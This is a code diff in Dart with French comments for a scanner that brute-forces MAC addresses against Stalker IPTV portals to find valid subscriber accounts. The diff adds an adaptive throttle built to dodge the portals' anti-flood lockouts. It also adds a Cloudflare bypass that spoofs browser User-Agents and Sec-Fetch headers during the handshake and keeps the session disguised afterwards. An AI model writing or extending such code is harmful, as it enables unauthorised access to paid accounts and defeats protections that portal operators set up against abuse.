@@ -80,6 +80,63 @@ class ScannerService {
     return smartScanOptimalThreads;
   }
 
+  // ── Auto-throttle anti-512 (backpressure adaptatif) ───────────────────────
+  /// Certains portails Stalker (ex. foli.live) protègent leur session MAC
+  /// par un anti-flood : au-delà d'un certain débit ils répondent 512
+  /// « connection failed » — ce qui peut faire perdre un MAC pourtant valide
+  /// avant d'atteindre account_info. Comme on ne peut pas redimensionner le
+  /// pool de threads en cours de scan, on injecte un DÉLAI croissant avant
+  /// chaque requête quand le taux de 512 grimpe, puis on le résorbe dès que
+  /// le serveur « respire » à nouveau. Le nombre de threads reste inchangé,
+  /// seul le débit effectif s'auto-régule.
+  static bool autoThrottleEnabled = true;
+  static final List<bool> _floodWindow = [];
+  static int _autoThrottleDelayMs = 0;
+  /// Nombre de réponses depuis le dernier hit (grand = scan non productif).
+  static int _respSinceHit = 99999;
+
+  /// Délai adaptatif courant (ms) à appliquer avant chaque requête.
+  static int get autoThrottleDelayMs => _autoThrottleDelayMs;
+
+  /// À appeler au démarrage de chaque scan.
+  static void resetAutoThrottle() {
+    _floodWindow.clear();
+    _autoThrottleDelayMs = 0;
+    _respSinceHit = 99999;
+  }
+
+  /// À appeler après CHAQUE réponse.
+  /// [isFlood] = true uniquement pour un 512 NON productif (ni hit).
+  /// [isHit]   = true si la réponse est un hit (valid == true).
+  ///
+  /// IMPORTANT : sur certains portails, les codes 512/404 défilent EN MÊME TEMPS
+  /// que des hits — le 512 y est un bruit de fond normal, pas un verrou
+  /// anti-flood. On ne ralentit donc JAMAIS un scan productif : tant que des
+  /// hits tombent, le délai se relâche même si le taux de 512 est élevé. Le
+  /// throttle ne s'engage que sur un vrai lock-out (512 massifs ET zéro hit).
+  static void recordThrottleSignal(bool isFlood, {bool isHit = false}) {
+    if (!autoThrottleEnabled) return;
+    if (isHit) {
+      _respSinceHit = 0;
+    } else if (_respSinceHit < 99999) {
+      _respSinceHit++;
+    }
+    _floodWindow.add(isFlood);
+    if (_floodWindow.length > 40) _floodWindow.removeAt(0);
+    if (_floodWindow.length < 12) return; // échantillon trop petit
+    final floods = _floodWindow.where((e) => e).length;
+    final rate = floods / _floodWindow.length;
+    // Scan productif = un hit dans les ~40 dernières réponses.
+    final productive = _respSinceHit < 40;
+    if (rate >= 0.30 && !productive) {
+      // Vrai lock-out anti-flood (512 massifs, aucun hit) → ralentir.
+      _autoThrottleDelayMs = (_autoThrottleDelayMs + 150).clamp(0, 2000);
+    } else if ((rate <= 0.10 || productive) && _autoThrottleDelayMs > 0) {
+      // Le serveur respire OU des hits tombent → réaccélérer.
+      _autoThrottleDelayMs = (_autoThrottleDelayMs - 100).clamp(0, 2000);
+    }
+  }
+
   // ── Codes HTTP "scannables" ─────────────────────────────────────────────
   /// Règle unifiée pour tous les analyseurs (scan normal, URLScan, Monkey) :
   /// un serveur est scannable dès qu'il répond avec un code qui atteste de
@@ -132,6 +189,34 @@ class ScannerService {
   // UA iPhone : débloque get_ordered_list sur certains portails qui ignorent le MAG UA
   static const _iphoneUa = 'Mozilla/5.0 (iPhone; CPU iPhone OS 16_0 like Mac OS X) '
       'AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.0 Mobile/15E148 Safari/604.1';
+
+  // ── Stratégie CF/Safari ───────────────────────────────────────────────────
+  /// Si Cloudflare bloque les UA STB au handshake (403 + marqueurs CF), on
+  /// réessaie avec un vrai UA navigateur + en-têtes navigateur. Beaucoup de
+  /// portails derrière CF (famille 900900…) filtrent sur l'User-Agent : un
+  /// boîtier STB est rejeté, un navigateur passe, et le portail traite quand
+  /// même le handshake Stalker (il vérifie le cookie MAC, pas l'UA).
+  static bool cfSafariFallback = true;
+  static const _browserUserAgents = [
+    'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.5 Safari/605.1.15',
+    'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+    'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36',
+  ];
+
+  /// Transforme des en-têtes STB en en-têtes « navigateur » : remplace l'UA,
+  /// retire la signature STB X-User-Agent et ajoute Accept / Accept-Language /
+  /// Sec-Fetch-* qu'un vrai navigateur envoie. Cookie MAC et Referer conservés.
+  static Map<String, String> _browserizeHeaders(Map<String, String> h, String browserUa) {
+    final b = Map<String, String>.from(h);
+    b['User-Agent'] = browserUa;
+    b.remove('X-User-Agent');
+    b['Accept'] = 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8';
+    b['Accept-Language'] = 'en-US,en;q=0.9';
+    b['Sec-Fetch-Site'] = 'same-origin';
+    b['Sec-Fetch-Mode'] = 'cors';
+    b['Sec-Fetch-Dest'] = 'empty';
+    return b;
+  }
 
   // ── MAG / Stalker STB User-Agents (modèles réels, firmwares réels) ──────
   static const _magUserAgents = [
@@ -2028,6 +2113,7 @@ class ScannerService {
     String? token;
     String? successMethod;
     String? successModel;
+    String cfBrowserUa = ''; // UA navigateur gagnant si handshake CF/Safari
     int _lastHandshakeCode = 0; // dernier code HTTP reçu (pour remplacer "NO TOKEN")
 
     final allMethods = [
@@ -2214,6 +2300,47 @@ class ScannerService {
       if (_lastHandshakeCode == 429 || _lastHandshakeCode == 503) break;
     }
 
+    // ── Phase 2.5 : stratégie CF/Safari (bypass Cloudflare par UA navigateur) ─
+    // Déclenchée quand Cloudflare a été détecté (403 + marqueurs CF) ou sur un
+    // 403 générique au handshake : on rejoue le handshake Stalker avec un vrai
+    // UA navigateur + en-têtes navigateur. Si ça passe, tout le reste de la
+    // session (get_profile, account_info, contenu) réutilisera ces en-têtes
+    // navigateur (voir cfBrowserUa plus bas) — sinon CF rebloquerait aussitôt.
+    if (cfSafariFallback && (token == null || token == 'null') &&
+        _lastHandshakeCode != 429 && _lastHandshakeCode != 503 &&
+        ((_wafHits[portalBase] ?? 0) > 0 || _lastHandshakeCode == 403)) {
+      for (final endpoint in endpoints.take(5)) {
+        for (final bUa in _browserUserAgents) {
+          final hsUrl = '$endpoint?type=stb&action=handshake&token=&prehash=0&JsHttpRequest=1-xml';
+          final hdrs = _browserizeHeaders(
+              _getMagHeaders(endpoint, serv, bUa, macDecode, ids['adid']!, ''), bUa);
+          try {
+            final (body, sc, cookieToken, retryAfterSecCf) = await _handshakeGet(hsUrl, hdrs, proxy: proxy);
+            print('[SHAMMA] [CF/Safari] handshake @ $endpoint -> $sc');
+            if (sc != null && sc > 0) _lastHandshakeCode = sc;
+            if (sc == 200 && body != null && !_isDebugDumpResponse(body)) {
+              String? t;
+              try { t = jsonDecode(body)['js']?['token']?.toString(); } catch (_) {
+                t = _extractTokenFromBody(body);
+              }
+              t ??= cookieToken; // token depuis Set-Cookie
+              if (t != null && t != 'null' && t.isNotEmpty) {
+                token = t;
+                hostEndpoint = endpoint;
+                successMethod = 'CF/Safari';
+                successModel = successModel ?? 'MAG250';
+                cfBrowserUa = bUa;
+                print('[SHAMMA] TOKEN OK [CF/Safari] @ $endpoint');
+                break;
+              }
+            }
+            if (sc == 429 || sc == 503) { if (proxy == null) _note429(portalBase, retryAfterSec: retryAfterSecCf); break; }
+          } catch (_) {}
+        }
+        if (token != null && token != 'null' && token.isNotEmpty) break;
+      }
+    }
+
     // ── Phase 3 : fallback prehash=262 (certains portails stricts) ───────────
     // Seulement si phases 1+2 ont échoué ET que le serveur n'a pas rate-limité.
     if ((token == null || token == 'null') &&
@@ -2304,9 +2431,15 @@ class ScannerService {
     // cas où on voudrait réactiver cette détection plus tard.
     _notePortalToken(portalBase, token);
 
-    final stbHeaders = _getMagHeaders(hostEndpoint, serv,
-        methods.firstWhere((m) => m['name'] == successMethod)['ua']!,
-        macDecode, ids['adid']!, token);
+    // Si le token a été obtenu via CF/Safari, TOUTE la session doit rester en
+    // mode navigateur (sinon Cloudflare rebloque get_profile/account_info).
+    final stbHeaders = cfBrowserUa.isNotEmpty
+        ? _browserizeHeaders(
+            _getMagHeaders(hostEndpoint, serv, cfBrowserUa, macDecode, ids['adid']!, token),
+            cfBrowserUa)
+        : _getMagHeaders(hostEndpoint, serv,
+            methods.firstWhere((m) => m['name'] == successMethod)['ua']!,
+            macDecode, ids['adid']!, token);
 
     // select=device_id — étape V5.2.6 : certains portails l'exigent avant d'accepter le compte.
     try {
